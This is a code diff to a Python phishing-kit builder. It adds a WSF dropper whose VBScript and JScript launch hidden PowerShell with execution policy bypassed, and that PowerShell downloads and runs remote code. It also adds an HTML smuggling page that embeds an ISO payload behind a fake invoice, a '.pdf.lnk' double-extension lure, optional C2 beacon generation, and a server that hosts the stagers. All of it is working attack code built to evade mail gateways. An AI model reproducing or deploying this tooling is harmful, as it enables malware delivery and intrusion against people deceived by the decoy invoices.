@@ -354,9 +354,94 @@ def build_pdf(out: str | Path, title: str = "Invoice", lines: Iterable[str] = ()
     return p
 
 
+# --------------------------------------------------------------------------- WSF
+def build_wsf(url: str, out: str | Path, *, title: str = "Document Preview") -> Path:
+    """WSF polyglot (JScript+VBS) cradle — survives where .hta is blocked."""
+    encoded = _ps_encoded(
+        "powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden "
+        f"-Command \"IEX (New-Object Net.WebClient).DownloadString('{_ps_sq(url)}')\""
+    )
+    body = f"""<?xml version="1.0"?>
+<package>
+  <job id="doc">
+    <script language="VBScript">
+      Set sh = CreateObject("WScript.Shell")
+      sh.Run "powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand {encoded}", 0, False
+    </script>
+    <script language="JScript">
+      var sh = new ActiveXObject("WScript.Shell");
+      sh.Run("powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand {encoded}", 0, false);
+    </script>
+  </job>
+</package>
+"""
+    p = Path(out)
+    p.parent.mkdir(parents=True, exist_ok=True)
+    p.write_text(body, encoding="utf-8")
+    return p
+
+
+# --------------------------------------------------------------------------- HTML smuggling
+def build_html_smuggle(out: str | Path, *, payload_name: str = "Invoice.iso",
+                       payload: bytes | None = None, payload_url: str | None = None,
+                       title: str = "Invoice INV-2041",
+                       button_text: str = "Download document") -> Path:
+    """Single-file HTML smuggle: the payload rides inside the page itself as
+    base64 (or is fetched same-origin) and JS hands it to the browser as a
+    download named `payload_name`. Bypasses gateway attachment detonation —
+    the mail gateway sees one benign .html file with no executable content.
+    """
+    import html as _html
+    import json as _json
+
+    if payload is not None:
+        import base64 as _b64
+
+        blob_b64 = _b64.b64encode(payload).decode()
+        chunks = [blob_b64[i:i + 8000] for i in range(0, len(blob_b64), 8000)]
+        fetch_js = (
+            "const b64 = " + _json.dumps(chunks) + ".join('');\n"
+            "const bin = atob(b64); const len = bin.length; const bytes = new Uint8Array(len);\n"
+            "for (let i=0;i<len;i++) bytes[i] = bin.charCodeAt(i);\n"
+            "save(new Blob([bytes], {type:'application/octet-stream'}));"
+        )
+    elif payload_url:
+        fetch_js = (
+            f"fetch({_json.dumps(payload_url)}).then(r=>r.blob()).then(save)"
+            ".catch(function(){document.getElementById('btn').textContent='Download failed - refresh the page';});"
+        )
+    else:
+        raise ValueError("build_html_smuggle needs payload bytes or payload_url")
+    body = f"""<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>{_html.escape(title)}</title>
+<style>body{{font-family:Segoe UI,Arial,sans-serif;background:#f4f4f4;color:#333;margin:40px;text-align:center}}
+button{{background:#0f6cbd;color:#fff;border:0;border-radius:2px;padding:12px 28px;font-size:15px;cursor:pointer}}</style></head>
+<body><h2>{_html.escape(title)}</h2><p>Your document is ready.</p>
+<button id="btn">{_html.escape(button_text)}</button>
+<script>
+function save(blob){{
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(blob);
+  a.download = {_json.dumps(payload_name)};
+  document.body.appendChild(a); a.click(); a.remove();
+  setTimeout(function(){{URL.revokeObjectURL(a.href);}}, 4000);
+}}
+function go(){{ {fetch_js} }}
+document.getElementById('btn').addEventListener('click', go);
+window.addEventListener('load', function(){{ setTimeout(go, 600); }});
+</script></body></html>
+"""
+    p = Path(out)
+    p.parent.mkdir(parents=True, exist_ok=True)
+    p.write_text(body, encoding="utf-8")
+    return p
+
+
 # --------------------------------------------------------------------------- bundle
 def build_bundle(out_dir: str | Path, *, stager_url: str, host: str,
-                 decoy_title: str = "Invoice INV-2041") -> dict[str, str]:
+                 decoy_title: str = "Invoice INV-2041",
+                 beacon_psk: str | bytes | None = None, c2_url: str | None = None,
+                 html_smuggle: bool = False) -> dict[str, str]:
     """Assemble the full delivery set: HTA, LNK, PDF decoy, ISO, stager."""
     d = Path(out_dir)
     d.mkdir(parents=True, exist_ok=True)
@@ -367,21 +452,72 @@ def build_bundle(out_dir: str | Path, *, stager_url: str, host: str,
     lnk = None
     if os.name == "nt":
         try:
-            lnk = build_lnk(d / (decoy_title.replace(" ", "_") + ".lnk"),
+            # ".pdf.lnk" with known-extensions hidden renders as "<title>.pdf".
+            lnk = build_lnk(d / (decoy_title.replace(" ", "_") + ".pdf.lnk"),
                             url=_with_query(stager_url, fmt="lnk"),
                             decoy_name=f"{decoy_title}.pdf")
         except Exception as exc:
             print(f"warning: LNK generation failed ({exc}); ISO will omit the .lnk", file=sys.stderr)
             lnk = None
+    wsf = build_wsf(_with_query(stager_url, fmt="wsf"), d / "Document.wsf", title=decoy_title)
     iso = build_iso(
         d / f"{host.replace('.', '_')}_documents.iso",
         {
             "INVOICE.PDF": pdf.read_bytes(),
             "DOCUMENT.HTA": hta.read_text(encoding="utf-8"),
+            "DOCUMENT.WSF": wsf.read_text(encoding="utf-8"),
             **({"INVOICE.LNK": lnk.read_bytes()} if lnk and lnk.exists() else {}),
             "README.TXT": f"{decoy_title}\r\n\r\nOpen the PDF for details.\r\n",
         },
         volume_label="DOCUMENTS",
     )
-    return {"stager": str(d / "stager.ps1"), "hta": str(hta), "pdf": str(pdf),
-            "lnk": str(lnk) if lnk else "", "iso": str(iso)}
+    result = {"stager": str(d / "stager.ps1"), "hta": str(hta), "pdf": str(pdf),
+              "lnk": str(lnk) if lnk else "", "iso": str(iso), "wsf": str(wsf)}
+    if beacon_psk is not None:
+        from ..c2.psbeacon import write_ps_beacon
+
+        beacon = write_ps_beacon(d / "beacon.ps1", c2_url or stager_url.rsplit("/", 1)[0],
+                                 beacon_psk, interval=60)
+        result["beacon"] = str(beacon)
+    if html_smuggle:
+        smuggled = build_html_smuggle(
+            d / "Document.html", payload_name=iso.name, payload=iso.read_bytes(),
+            title=decoy_title)
+        result["html_smuggle"] = str(smuggled)
+    return result
+
+
+# --------------------------------------------------------------------------- hosting
+_STATIC_TYPES = {
+    ".ps1": "text/plain; charset=utf-8", ".hta": "text/html; charset=utf-8",
+    ".html": "text/html; charset=utf-8", ".wsf": "text/xml; charset=utf-8",
+    ".pdf": "application/pdf", ".iso": "application/octet-stream",
+    ".lnk": "application/octet-stream", ".vbs": "text/plain; charset=utf-8",
+    ".txt": "text/plain; charset=utf-8", ".gif": "image/gif",
+}
+
+
+def serve_dir(directory: str | Path, host: str = "0.0.0.0", port: int = 8088) -> None:
+    """Host a built lure bundle (beacon.ps1/stagers) for cradle downloads.
+
+    In production Caddy/nginx serves this directory directly; this is the
+    no-dependency fallback for lab/internal segments.
+    """
+    from ..net.web import HttpServer, Request, Response, Router
+
+    root = Path(directory).resolve()
+    router = Router()
+
+    @router.route("GET", r"/(?P<path>.+)")
+    def _file(req: Request, p: dict) -> Response:
+        target = (root / p["path"]).resolve()
+        if root not in target.parents and target != root:
+            return Response.text("not found", 404)
+        if not target.is_file():
+            return Response.text("not found", 404)
+        ctype = _STATIC_TYPES.get(target.suffix.lower(), "application/octet-stream")
+        return Response(200, target.read_bytes(), {"Content-Type": ctype})
+
+    server = HttpServer(router, host, port)
+    print(f"serving {root} on http://{host}:{server.port}", file=sys.stderr)
+    server.serve_forever()
